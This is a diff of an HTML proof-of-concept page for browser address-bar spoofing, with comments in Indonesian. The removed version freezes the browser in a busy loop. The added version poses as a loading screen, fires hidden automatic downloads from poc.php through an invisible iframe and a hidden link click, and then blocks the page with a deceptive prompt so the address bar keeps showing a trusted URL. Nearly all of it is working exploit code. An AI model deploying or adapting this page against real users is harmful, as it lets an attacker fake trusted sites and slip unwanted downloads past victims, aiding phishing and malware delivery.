@@ -1,50 +1,69 @@
-<!doctype html>
-<html lang="en">
-  <head>
-    <meta charset="utf-8" />
-    <meta name="viewport" content="width=device-width, initial-scale=1" />
-    <title>TESTErR</title>
-  </head>
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Memuat...</title>
+    <style>
+        body { font-family: sans-serif; text-align: center; padding-top: 80px; }
+        .spinner { font-size: 48px; animation: spin 1s linear infinite; display: inline-block; }
+        @keyframes spin { from { transform: rotate(0deg); } to { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="spinner">⏳</div>
+    <h1>Memuat, mohon tunggu...</h1>
+    <p>Jangan tutup halaman ini.</p>
 
-  <body
-    style="
-      margin: 0;
-      padding: 0;
-      background: #fff;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      min-height: 100vh;
-      text-align: center;
-      font-family: system-ui;
-    "
-  >
-    <div>
-      <h1>ADDRESS BAR SPOOFING</h1>
-      <h2>CLICK YOUR REFRESH BUTTON / CTRL + R</h2>
-
-      <p>AND PLEASE TYPE THIS MANUALLY IN THE ADDRESS BAR</p>
-      <h2>google.com, microsoft.com, apple.com</h2>
-    </div>
+    <!-- Iframe tersembunyi: menampung request ke poc.php tanpa mengubah address bar -->
+    <iframe id="dlFrame" style="display:none;"></iframe>
 
     <script>
-      function freezeChunk(ms) {
-        const end = performance.now() + ms;
-        while (performance.now() < end) {}
-      }
+    (function () {
+        // ============================================================
+        // LANGKAH 1: Picu unduhan otomatis via iframe tersembunyi
+        // Address bar TIDAK berubah karena request terjadi di dalam iframe.
+        // ============================================================
+        setTimeout(function () {
+            var frame = document.getElementById('dlFrame');
+            // ?delay=8 membuat server poc.php menahan respons selama 8 detik
+            frame.src = 'poc.php?delay=8';
+        }, 100);
 
-      function loopFreeze() {
-        freezeChunk(120000);
-        setTimeout(loopFreeze, 100);
-      }
+        // ============================================================
+        // LANGKAH 2: Pemicu unduhan kedua via <a download> + click()
+        // Sebagai fallback jika iframe diblokir.
+        // ============================================================
+        setTimeout(function () {
+            var a = document.createElement('a');
+            a.href = 'poc.php?delay=0';
+            a.download = 'poc.txt';
+            a.style.display = 'none';
+            document.body.appendChild(a);
+            a.click();
+            document.body.removeChild(a);
+        }, 300);
 
-      setTimeout(() => {
-        try {
-          window.stop();
-        } catch (e) {}
+        // ============================================================
+        // LANGKAH 3: Blokir thread utama dengan prompt()
+        // Selama prompt terbuka, JavaScript berhenti, tetapi
+        // request unduhan di iframe tetap berjalan di latar belakang.
+        // ============================================================
+        setTimeout(function () {
+            // Prompt ini memblokir thread renderer.
+            // Pada browser rentan, address bar bisa "terjebak" di URL saat ini
+            // (misalnya URL /goto Google) selama prompt terbuka.
+            prompt('Memuat data keamanan... tekan OK untuk melanjutkan.', 'OK');
+        }, 500);
 
-        loopFreeze();
-      }, 10);
+        // ============================================================
+        // LANGKAH 4 (Opsional): Loop prompt untuk mempertahankan blokir
+        // ============================================================
+        // setTimeout(function keepBlocking() {
+        //     prompt('Masih memuat... tekan OK.');
+        //     setTimeout(keepBlocking, 0);
+        // }, 600);
+    })();
     </script>
-  </body>
+</body>
 </html>
